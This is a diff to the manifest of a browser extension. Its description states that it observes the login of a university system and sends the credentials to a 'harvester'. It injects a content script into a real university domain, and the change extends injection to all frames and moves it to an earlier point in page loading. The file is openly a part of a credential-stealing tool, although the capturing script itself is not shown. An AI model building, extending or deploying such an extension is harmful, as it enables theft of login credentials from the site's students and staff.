@@ -1,7 +1,7 @@
 {
   "manifest_version": 3,
   "name": "SGA Sesion Observer",
-  "version": "1.0.0",
+  "version": "1.0.1",
   "description": "Observa el inicio de sesion del SGA y envia las credenciales al harvester local.",
   "key": "MFgwEgYHKoZIbkgBAQYHKoZIbkgEGQNCAARFLv2TAFyiZ4unLkRVH9Sea2Sxr7WmUPNyZSDpzzmIuGWftNqqM0uNZGY+Nx+s4lx0jln+BWzpe8jLXyf/QNoE",
   "permissions": [],
@@ -14,7 +14,8 @@
         "http://oti.unac.edu.pe/*"
       ],
       "js": ["content.js"],
-      "run_at": "document_idle"
+      "all_frames": true,
+      "run_at": "document_end"
     }
   ]
 }
